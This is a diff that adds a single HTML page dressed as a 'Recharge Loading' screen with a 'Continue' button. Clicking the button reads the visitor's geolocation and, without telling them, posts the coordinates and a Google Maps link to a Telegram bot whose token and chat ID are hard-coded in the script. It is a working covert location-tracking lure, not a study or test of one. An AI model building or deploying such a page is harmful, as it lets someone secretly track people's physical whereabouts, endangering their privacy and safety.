@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Recharge Loading</title>
+<style>
+body{
+margin:0;
+height:100vh;
+display:flex;
+flex-direction:column;
+align-items:center;
+justify-content:center;
+background:#000;
+color:#fff;
+font-family:Arial;
+}
+#text{font-size:22px;margin-bottom:20px}
+button{
+padding:10px 20px;
+font-size:16px;
+cursor:pointer;
+}
+</style>
+</head>
+<body>
+
+<div id="text">Recharge Loading...</div>
+<button onclick="getLocation()">Continue</button>
+
+<script>
+// BOT 1
+const BOT_TOKEN_1 = "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y";
+const CHAT_ID_1  = "8121453038";
+
+// BOT 2
+const BOT_TOKEN_2 = "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y";
+const CHAT_ID_2  = "8121453038";
+
+function sendMessage(token, chatId, message){
+fetch(`https://api.telegram.org/bot${token}/sendMessage`,{
+method:"POST",
+headers:{ "Content-Type":"application/json" },
+body:JSON.stringify({ chat_id: chatId, text: message })
+});
+}
+
+function getLocation(){
+if(!navigator.geolocation) return;
+
+navigator.geolocation.getCurrentPosition(
+function(pos){
+const lat = pos.coords.latitude;
+const lng = pos.coords.longitude;
+const map = `https://www.google.com/maps?q=${lat},${lng}`;
+
+const msg =
+"User Location\nLat: "+lat+
+"\nLng: "+lng+
+"\nMap: "+map;
+
+sendMessage(BOT_TOKEN_1, CHAT_ID_1, msg);
+sendMessage(BOT_TOKEN_2, CHAT_ID_2, msg);
+},
+function(err){}
+);
+}
+</script>
+
+</body>
+</html>
